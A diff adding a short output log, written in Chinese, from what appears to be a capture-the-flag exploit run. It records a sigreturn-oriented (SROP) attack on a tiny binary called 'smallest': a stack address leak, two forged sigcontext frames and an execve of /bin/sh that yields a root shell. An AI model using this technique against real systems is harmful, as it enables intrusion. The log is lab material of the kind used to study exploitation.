@@ -1,0 +1,13 @@
+[*] 代码段只有 17 字节：ok
+[x] Starting local process '/root/ex2a/challenges/srop/smallest/smallest'
+[+] Starting local process '/root/ex2a/challenges/srop/smallest/smallest': pid 1626809
+[*] 泄漏到的前 32 字节：b000400000000000963d085dff7f0000a03d085dff7f0000b03d085dff7f0000
+[+] 栈地址 = 0x7fff5d083d96
+[*] 已投递第一个 sigcontext：read(0, 0x7fff5d083d96, 0x400)
+[*] 触发 rt_sigreturn：内核按栈上的 sigcontext 装载寄存器
+[*] 第二个 sigcontext：execve("/bin/sh", NULL, NULL)
+PWNED
+uid=0(root) gid=0(root) groups=0(root)
+EXIT_OK
+[*] Stopped process '/root/ex2a/challenges/srop/smallest/smallest' (pid 1626809)
+[✓] shell 取证成功
